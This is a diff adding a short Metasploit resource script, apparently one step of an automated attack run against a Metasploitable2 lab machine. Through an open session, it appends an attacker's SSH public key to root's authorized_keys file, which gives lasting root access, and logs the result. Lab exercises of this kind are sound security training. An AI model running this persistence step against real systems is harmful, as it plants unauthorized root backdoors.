@@ -1,0 +1,8 @@
+setg ConsoleLogging true
+spool /home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/logs/R05_change_sshkey.log
+sessions -l
+sessions -C 'mkdir -p /root/.ssh; echo 'ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQC_kali_key' >> /root/.ssh/authorized_keys; cat /root/.ssh/authorized_keys' -i 1
+sleep 4
+sessions -l
+spool off
+exit -y
